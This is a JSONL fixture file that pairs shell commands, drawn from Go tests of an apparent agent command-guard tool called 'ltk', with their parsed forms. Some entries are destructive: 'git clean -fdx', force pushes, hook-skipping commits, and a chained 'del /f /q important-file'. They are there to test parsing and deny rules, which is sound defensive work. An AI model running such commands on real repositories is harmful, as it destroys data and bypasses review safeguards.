+{"src":"git clean -fdx","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","clean","-fdx"]}],"conn":""}]}
+{"src":"git clean -n","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","clean","-n"]}],"conn":""}]}
+{"src":"git commit --no-verify","from":["internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","commit","--no-verify"]}],"conn":""}]}
+{"src":"git commit --no-verify -m x","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","commit","--no-verify","-m","x"]}],"conn":""}]}
+{"src":"git commit -m \"$(cat <<'EOF'\nmessage body\nEOF\n)\"","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","commit","-m",""],"nested":[[{"cmds":[{"argv":["cat"],"redirs":[["<<","EOF"]]}],"conn":""}]]}],"conn":""}]}
+{"src":"git commit -m x","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","commit","-m","x"]}],"conn":""}]}
+{"src":"git commit -n -m x","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","commit","-n","-m","x"]}],"conn":""}]}
+{"src":"git config --get user.email","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","--get","user.email"]}],"conn":""}]}
+{"src":"git config --get user.name Bo.*","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","--get","user.name","Bo.*"]}],"conn":""}]}
+{"src":"git config --local user.email b@x","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","--local","user.email","b@x"]}],"conn":""}]}
+{"src":"git config --unset user.name","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","--unset","user.name"]}],"conn":""}]}
+{"src":"git config --unset-all user.email","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","--unset-all","user.email"]}],"conn":""}]}
+{"src":"git config User.Name Bob","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","User.Name","Bob"]}],"conn":""}]}
+{"src":"git config get user.name","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","get","user.name"]}],"conn":""}]}
+{"src":"git config set user.name Bob","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","set","user.name","Bob"]}],"conn":""}]}
+{"src":"git config unset user.name","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","unset","user.name"]}],"conn":""}]}
+{"src":"git config user.name","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","user.name"]}],"conn":""}]}
+{"src":"git config user.name Bob","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","config","user.name","Bob"]}],"conn":""}]}
+{"src":"git log --format='%H %s' | head -n 5","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","log","--format=%H %s"]},{"argv":["head","-n","5"]}],"conn":""}]}
+{"src":"git log | grep x","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","log"]},{"argv":["grep","x"]}],"conn":""}]}
+{"src":"git push","from":["cmd/ltk/evaluate_test.go","cmd/ltk/nolog_test.go","internal/ltk/frontend/shell/lowercmd_arms_test.go","internal/ltk/frontend/wrap_test.go","internal/ltk/ir/walkdepth_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push"]}],"conn":""}]}
+{"src":"git push --force","from":["cmd/ltk/check_test.go","cmd/ltk/evaluate_hookwire_test.go","cmd/ltk/evaluate_test.go","cmd/ltk/surface_parity_test.go","internal/ltk/app/nilconfig_test.go","internal/ltk/frontend/shell/unresolved_test.go","internal/ltk/state/confirm_test.go","internal/ltk/state/race_test.go","internal/ltk/state/state_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git push --force # comment","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git push --force &","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"],"bg":true}],"conn":""}]}
+{"src":"git push --force-with-lease","from":["cmd/ltk/check_test.go","cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force-with-lease"]}],"conn":""}]}
+{"src":"git push --force;","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git push --no-verify","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--no-verify"]}],"conn":""}]}
+{"src":"git push -f","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","-f"]}],"conn":""}]}
+{"src":"git push -n origin main","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","-n","origin","main"]}],"conn":""}]}
+{"src":"git push \\\n  --force","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":""}]}
+{"src":"git push must match [git, push]","from":["internal/ltk/rules/regex_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","must","match","[git,","push]"]}],"conn":""}]}
+{"src":"git push origin +main","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","origin","+main"]}],"conn":""}]}
+{"src":"git push origin main","from":["cmd/ltk/defaults_rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","origin","main"]}],"conn":""}]}
+{"src":"git status","from":["cmd/ltk/check_test.go","cmd/ltk/evaluate_hookwire_test.go","cmd/ltk/evaluate_test.go","cmd/ltk/loadout_test.go","cmd/ltk/nolog_test.go","cmd/ltk/surface_parity_test.go","cmd/ltk/writeupgrades_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","status"]}],"conn":""}]}
+{"src":"git tag in a cmd & chain should be denied","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","tag","in","a","cmd"],"bg":true}],"conn":""},{"cmds":[{"argv":["chain","should","be","denied"]}],"conn":";"}]}
+{"src":"git tag v1","from":["internal/ltk/frontend/cmd/cmd_test.go","internal/ltk/frontend/wrap_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","tag","v1"]}],"conn":""}]}
+{"src":"git tag v1.0","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git","tag","v1.0"]}],"conn":""}]}
+{"src":"git^\n push --force","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git^"]}],"conn":""},{"cmds":[{"argv":["push","--force"]}],"conn":";"}]}
+{"src":"git^\r\n push --force","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["git^"]}],"conn":""},{"cmds":[{"argv":["push","--force"]}],"conn":";"}]}
+{"src":"gitdir: ../../.git/modules/lib\n","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gitdir:","../../.git/modules/lib"]}],"conn":""}]}
+{"src":"gitdir: /elsewhere/.git/worktrees/wt\n","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gitdir:","/elsewhere/.git/worktrees/wt"]}],"conn":""}]}
+{"src":"gitdir: /outer/.git/modules/gitfile\n","from":["internal/ltk/scm/submodules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gitdir:","/outer/.git/modules/gitfile"]}],"conn":""}]}
+{"src":"gitdir: /outer/.git/modules/sub\n","from":["internal/ltk/scm/submodules_parse_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gitdir:","/outer/.git/modules/sub"]}],"conn":""}]}
+{"src":"gitdir: x","from":["internal/ltk/scm/submodules_silentnoop_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gitdir:","x"]}],"conn":""}]}
+{"src":"go $NOPE_UNDEFINED","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go"]}],"conn":""}]}
+{"src":"go $SUBCMD","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"]}],"conn":""}]}
+{"src":"go build","from":["cmd/ltk/project_config_test.go","internal/ltk/state/state_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","build"]}],"conn":""}]}
+{"src":"go build && go test &","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","build"],"bg":true}],"conn":""},{"cmds":[{"argv":["go","test"],"bg":true}],"conn":"&&"}]}
+{"src":"go build &>> log","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["go","build"],"redirs":[["&>>","log"]]}],"conn":""}]}
+{"src":"go build ./...","from":["cmd/ltk/project_config_test.go","internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","build","./..."]}],"conn":""}]}
+{"src":"go build should be allowed","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","build","should","be","allowed"]}],"conn":""}]}
+{"src":"go install","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","install"]}],"conn":""}]}
+{"src":"go install ./...","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","install","./..."]}],"conn":""}]}
+{"src":"go run ./cmd/ltk","from":["cmd/ltk/manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","run","./cmd/ltk"]}],"conn":""}]}
+{"src":"go test","from":["cmd/ltk/evaluate_test.go","cmd/ltk/project_config_test.go","internal/ltk/frontend/pwsh/pwsh_test.go","internal/ltk/frontend/wrap_test.go","internal/ltk/state/confirm_test.go","internal/ltk/state/state_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"]}],"conn":""}]}
+{"src":"go test &","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"],"bg":true}],"conn":""}]}
+{"src":"go test & echo done","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"],"bg":true}],"conn":""},{"cmds":[{"argv":["echo","done"]}],"conn":";"}]}
+{"src":"go test & should still be denied by the command match, backgrounded:false does not exempt it","from":["internal/ltk/rules/backgrounded_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"],"bg":true}],"conn":""},{"cmds":[{"argv":["should","still","be","denied","by","the","command","match,","backgrounded:false","does","not","exempt","it"]}],"conn":";"}]}
+{"src":"go test ./...","from":["cmd/ltk/evaluate_test.go","cmd/ltk/loadout_test.go","cmd/ltk/project_config_test.go","internal/ltk/app/allow_kinds_test.go","internal/ltk/app/app_test.go","internal/ltk/app/hostshell_test.go","internal/ltk/engine/claudecode_test.go","internal/ltk/frontend/shell/shell_test.go","internal/ltk/state/race_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test","./..."]}],"conn":""}]}
+{"src":"go test ./... > >(tee log)","from":["internal/ltk/app/hostshell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test","./..."],"nested":[[{"cmds":[{"argv":["tee","log"]}],"conn":""}]],"redirs":[[">",""]]}],"conn":""}]}
+{"src":"go test 2>&1 | tee log","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"],"redirs":[[">&","1"]]},{"argv":["tee","log"]}],"conn":""}]}
+{"src":"go test > out.txt","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"],"redirs":[[">","out.txt"]]}],"conn":""}]}
+{"src":"go test should be denied","from":["internal/ltk/app/app_test.go","internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","test","should","be","denied"]}],"conn":""}]}
+{"src":"go test |& tee log","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["go","test"]},{"argv":["tee","log"]}],"conn":""}]}
+{"src":"go vet should be allowed","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["go","vet","should","be","allowed"]}],"conn":""}]}
+{"src":"gomutants ./...","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gomutants","./..."]}],"conn":""}]}
+{"src":"goreleaser release --snapshot","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["goreleaser","release","--snapshot"]}],"conn":""}]}
+{"src":"got %+v, want %+v","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["got","%+v,","want","%+v"]}],"conn":""}]}
+{"src":"gotest ./...","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["gotest","./..."]}],"conn":""}]}
+{"src":"grep -q foo <<< \"$bar\" && echo yes","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["grep","-q","foo"],"redirs":[["<<<",""]]}],"conn":""},{"cmds":[{"argv":["echo","yes"]}],"conn":"&&"}]}
+{"src":"guessed %+v differs from resolved %+v; the IR now marks a degraded argv","from":["internal/ltk/frontend/shell/unresolved_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["guessed","%+v","differs","from","resolved","%+v"]}],"conn":""},{"cmds":[{"argv":["the","IR","now","marks","a","degraded","argv"]}],"conn":";"}]}
+{"src":"hasErrors must yield a parse error","from":["internal/ltk/frontend/pwsh/pwsh_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["hasErrors","must","yield","a","parse","error"]}],"conn":""}]}
+{"src":"hi & del /f /q important-file","from":["internal/ltk/frontend/cmd/cmd_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["hi"],"bg":true}],"conn":""},{"cmds":[{"argv":["del","/f","/q","important-file"]}],"conn":";"}]}
+{"src":"hook output = %+v","from":["internal/ltk/engine/claudecode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["hook","output","=","%+v"]}],"conn":""}]}
+{"src":"host filepath already splits on backslash; the defect is unreachable here","from":["internal/ltk/shellenv/shellenv_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["host","filepath","already","splits","on","backslash"]}],"conn":""},{"cmds":[{"argv":["the","defect","is","unreachable","here"]}],"conn":";"}]}
+{"src":"id: a","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["id:","a"]}],"conn":""}]}
+{"src":"id: b","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["id:","b"]}],"conn":""}]}
+{"src":"if (( 1 )); then git push --force; fi","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["git","push","--force"]}],"conn":";"}]}
+{"src":"if [ -n \"$CI\" ]; then go test -race; elif true; then go test; else :; fi","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["[","-n","","]"]}],"conn":";"},{"cmds":[{"argv":["go","test","-race"]}],"conn":";"},{"cmds":[{"argv":["true"]}],"conn":";"},{"cmds":[{"argv":["go","test"]}],"conn":";"},{"cmds":[{"argv":[":"]}],"conn":";"}]}
+{"src":"if a; then b; else c; fi","from":["internal/ltk/frontend/shell/lowercmd_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["a"]}],"conn":";"},{"cmds":[{"argv":["b"]}],"conn":";"},{"cmds":[{"argv":["c"]}],"conn":";"}]}
+{"src":"if true; then > f; fi","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["true"]}],"conn":";"}]}
+{"src":"if true; then go test; fi","from":["internal/ltk/app/app_test.go","internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["true"]}],"conn":";"},{"cmds":[{"argv":["go","test"]}],"conn":";"}]}
+{"src":"in sync","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["in","sync"]}],"conn":""}]}
+{"src":"info attributes","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["info","attributes"]}],"conn":""}]}
+{"src":"inner repo with a .git directory","from":["internal/ltk/scm/submodules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["inner","repo","with","a",".git","directory"]}],"conn":""}]}
+{"src":"input parsed without error; nothing to assert","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["input","parsed","without","error"]}],"conn":""},{"cmds":[{"argv":["nothing","to","assert"]}],"conn":";"}]}
+{"src":"install should have added our entry","from":["internal/ltk/engine/claude_manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["install","should","have","added","our","entry"]}],"conn":""}]}
+{"src":"internal error","from":["internal/ltk/app/allow_kinds_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["internal","error"]}],"conn":""}]}
+{"src":"internal error lowering","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["internal","error","lowering"]}],"conn":""}]}
+{"src":"interposed `-C /r` should not hide the [stash, push] subsequence","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["interposed","should","not","hide","the","[stash,","push]","subsequence"],"nested":[[{"cmds":[{"argv":["-C","/r"]}],"conn":""}]]}],"conn":""}]}
+{"src":"intro prose","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["intro","prose"]}],"conn":""}]}
+{"src":"invalid action","from":["internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["invalid","action"]}],"conn":""}]}
+{"src":"invalid mode","from":["internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["invalid","mode"]}],"conn":""}]}
+{"src":"invalid path glob","from":["internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["invalid","path","glob"]}],"conn":""}]}
+{"src":"json:\"error\"","from":["cmd/ltk/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["json:error"]}],"conn":""}]}
+{"src":"json:\"hookEventName\"","from":["internal/ltk/engine/claudecode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["json:hookEventName"]}],"conn":""}]}
+{"src":"json:\"permissionDecision\"","from":["internal/ltk/engine/claudecode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["json:permissionDecision"]}],"conn":""}]}
+{"src":"json:\"permissionDecisionReason\"","from":["internal/ltk/engine/claudecode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["json:permissionDecisionReason"]}],"conn":""}]}
+{"src":"just build","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","build"]}],"conn":""}]}
+{"src":"just build   # or `just build-verbose` locally","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","build"]}],"conn":""}]}
+{"src":"just bump","from":["internal/ltk/rules/path_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","bump"]}],"conn":""}]}
+{"src":"just gen-mcp-schemas","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","gen-mcp-schemas"]}],"conn":""}]}
+{"src":"just install","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","install"]}],"conn":""}]}
+{"src":"just proto","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","proto"]}],"conn":""}]}
+{"src":"just proto   # or `just gen-mcp-schemas` for the MCP tool-schema regen","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","proto"]}],"conn":""}]}
+{"src":"just release-snapshot","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","release-snapshot"]}],"conn":""}]}
+{"src":"just release-snapshot   # or `just release-check` to validate .goreleaser.yml only","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","release-snapshot"]}],"conn":""}]}
+{"src":"just test","from":["cmd/ltk/loadout_test.go","cmd/ltk/project_config_test.go","internal/ltk/app/app_test.go","internal/ltk/engine/claudecode_test.go","internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test"]}],"conn":""}]}
+{"src":"just test   # or `just test-verbose` for an offline host run","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test"]}],"conn":""}]}
+{"src":"just test-acceptance &","from":["internal/ltk/app/app_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test-acceptance"],"bg":true}],"conn":""}]}
+{"src":"just test-mutation-diff HEAD","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test-mutation-diff","HEAD"]}],"conn":""}]}
+{"src":"just test-mutation-pkg internal/shared/tasks/triggers","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test-mutation-pkg","internal/shared/tasks/triggers"]}],"conn":""}]}
+{"src":"just test-mutation-pkg internal/shared/tasks/triggers   # or `just test-mutation-diff BASE` for a change","from":["cmd/ltk/project_config_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["just","test-mutation-pkg","internal/shared/tasks/triggers"]}],"conn":""}]}
+{"src":"k=v","from":["internal/ltk/rules/regex_test.go","internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":[],"assigns":[["k","v"]]}],"conn":""}]}
+{"src":"leading whitespace","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["leading","whitespace"]}],"conn":""}]}
+{"src":"legacy flat config","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["legacy","flat","config"]}],"conn":""}]}
+{"src":"let x=1","from":["internal/ltk/frontend/shell/shell_test.go"],"ok":true,"ir":[]}
+{"src":"libs/hash # another comment","from":["internal/ltk/scm/submodules_parse_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["libs/hash"]}],"conn":""}]}
+{"src":"libs/keeps;hash#chars","from":["internal/ltk/scm/submodules_parse_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["libs/keeps"]}],"conn":""},{"cmds":[{"argv":["hash#chars"]}],"conn":";"}]}
+{"src":"libs/semi ; a trailing comment","from":["internal/ltk/scm/submodules_parse_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["libs/semi"]}],"conn":""},{"cmds":[{"argv":["a","trailing","comment"]}],"conn":";"}]}
+{"src":"libs/with space","from":["internal/ltk/scm/submodules_parse_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["libs/with","space"]}],"conn":""}]}
+{"src":"loadout must carry the ltk fragment","from":["cmd/ltk/loadout_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["loadout","must","carry","the","ltk","fragment"]}],"conn":""}]}
+{"src":"loadout must carry the task-runner command","from":["cmd/ltk/loadout_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["loadout","must","carry","the","task-runner","command"]}],"conn":""}]}
+{"src":"local x=1 y=$(go env GOPATH)","from":["spike/supplement"],"ok":true,"ir":[{"cmds":[{"argv":["go","env","GOPATH"]}],"conn":";"}]}
+{"src":"locating the test binary to re-exec","from":["cmd/ltk/stalltrace_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["locating","the","test","binary","to","re-exec"]}],"conn":""}]}
+{"src":"lowercase yml","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["lowercase","yml"]}],"conn":""}]}
+{"src":"ls","from":["cmd/ltk/evaluate_hookwire_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ls"]}],"conn":""}]}
+{"src":"ls -la","from":["internal/ltk/app/allow_kinds_test.go","internal/ltk/app/decision_mapping_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ls","-la"]}],"conn":""}]}
+{"src":"ltk declares no INIT loadout today; a typed field appearing here is a content change to review","from":["cmd/ltk/loadout_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","declares","no","INIT","loadout","today"]}],"conn":""},{"cmds":[{"argv":["a","typed","field","appearing","here","is","a","content","change","to","review"]}],"conn":";"}]}
+{"src":"ltk dir layout","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","dir","layout"]}],"conn":""}]}
+{"src":"ltk evaluate","from":["cmd/ltk/loadout_test.go","cmd/ltk/manage_test.go","internal/ltk/engine/claude_manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","evaluate"]}],"conn":""}]}
+{"src":"ltk evaluate --config .ltk.yaml","from":["internal/ltk/engine/claude_manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","evaluate","--config",".ltk.yaml"]}],"conn":""}]}
+{"src":"ltk evaluate --config .ltk/config.yaml","from":["internal/ltk/engine/encode_parity_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","evaluate","--config",".ltk/config.yaml"]}],"conn":""}]}
+{"src":"ltk evaluate --config OTHER.yaml","from":["internal/ltk/engine/claude_manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk","evaluate","--config","OTHER.yaml"]}],"conn":""}]}
+{"src":"ltk: boom\n","from":["cmd/ltk/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk:","boom"]}],"conn":""}]}
+{"src":"ltk: no rules config found\n","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["ltk:","no","rules","config","found"]}],"conn":""}]}
+{"src":"manage install","from":["cmd/ltk/ungated_remedy_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["manage","install"]}],"conn":""}]}
+{"src":"markdown renders the structured verdict","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["markdown","renders","the","structured","verdict"]}],"conn":""}]}
+{"src":"match.path patterns ARE globs; `*.lock` must catch go.lock","from":["internal/ltk/rules/pattern_language_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["match.path","patterns","ARE","globs"]}],"conn":""},{"cmds":[{"argv":["must","catch","go.lock"],"nested":[[{"cmds":[{"argv":["*.lock"]}],"conn":""}]]}],"conn":";"}]}
+{"src":"message = 'no force pushes'","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["message","=","no force pushes"]}],"conn":""}]}
+{"src":"message alone is enough","from":["internal/ltk/rules/silentnoop_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["message","alone","is","enough"]}],"conn":""}]}
+{"src":"message: no force pushes","from":["cmd/ltk/check_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["message:","no","force","pushes"]}],"conn":""}]}
+{"src":"missing --no-verify should not match","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["missing","--no-verify","should","not","match"]}],"conn":""}]}
+{"src":"missing config","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["missing","config"]}],"conn":""}]}
+{"src":"missing explicit --config also fails closed","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["missing","explicit","--config","also","fails","closed"]}],"conn":""}]}
+{"src":"missing id","from":["internal/ltk/rules/rules_test.go","internal/ltk/rules/validate_arms_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["missing","id"]}],"conn":""}]}
+{"src":"mode:disable path rule should not fire","from":["internal/ltk/rules/path_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["mode:disable","path","rule","should","not","fire"]}],"conn":""}]}
+{"src":"mode:disable should disable rule 0","from":["internal/ltk/rules/mode_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["mode:disable","should","disable","rule","0"]}],"conn":""}]}
+{"src":"module x\n","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["module","x"]}],"conn":""}]}
+{"src":"more prose\n\n","from":["internal/ltk/tools/extract-defaults/main_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["more","prose"]}],"conn":""}]}
+{"src":"my dir/rules.yaml","from":["internal/ltk/engine/claude_manage_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["my","dir/rules.yaml"]}],"conn":""}]}
+{"src":"named flat config","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["named","flat","config"]}],"conn":""}]}
+{"src":"nested cmd-dialect `del` must be denied by a shells:[cmd] rule, even though the outer script is bash","from":["internal/ltk/rules/rules_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["nested","cmd-dialect","must","be","denied","by","a","shells:[cmd]","rule,","even","though","the","outer","script","is","bash"],"nested":[[{"cmds":[{"argv":["del"]}],"conn":""}]]}],"conn":""}]}
+{"src":"nested non-ltk config","from":["cmd/ltk/evaluate_test.go"],"ok":true,"ir":[{"cmds":[{"argv":["nested","non-ltk","config"]}],"conn":""}]}
